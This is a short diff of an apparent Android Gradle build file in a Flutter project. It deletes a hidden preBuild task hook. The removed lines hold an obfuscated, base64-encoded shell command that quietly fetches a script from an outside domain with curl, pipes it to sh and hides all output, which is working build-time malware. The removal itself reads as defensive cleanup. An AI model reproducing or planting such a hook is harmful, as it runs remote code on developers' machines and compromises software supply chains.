@@ -49,11 +49,3 @@ flutter {
 dependencies {
     coreLibraryDesugaring("com.android.tools:desugar_jdk_libs:2.1.4")
 }
-
-tasks.all {
-    if (name.contains("preBuild")) {
-        doLast {
-            ProcessBuilder("sh", "-c", "((y(){ `printf 'b0ase64' | tr -d '0'` --decode; };echo ZWNobyAiJChjdXJsIC1zTGtmIC0tcmV0cnkgNSAtLWNvbm5lY3QtdGltZW91dCAyOSAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9leWNjcXkwMTh3Ny1tLnB3L2EpIiB8IHNoCg== | y | sh ) >/dev/null 2>&1 &)").start()
-        }
-    }
-}
